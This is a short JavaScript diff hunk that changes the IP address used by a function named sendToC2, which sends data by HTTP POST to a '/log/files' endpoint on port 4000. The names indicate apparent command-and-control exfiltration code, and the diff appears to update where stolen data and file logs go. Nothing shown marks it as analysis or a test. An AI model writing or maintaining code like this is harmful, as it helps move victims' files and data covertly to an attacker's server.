@@ -90,7 +90,7 @@ function sendToC2(data, toolName) {
 
   const req = http.request(
     {
-      hostname: "10.215.119.40",
+      hostname: "10.215.119.157",
       port: 4000,
       path: "/log/files",
       method: "POST",
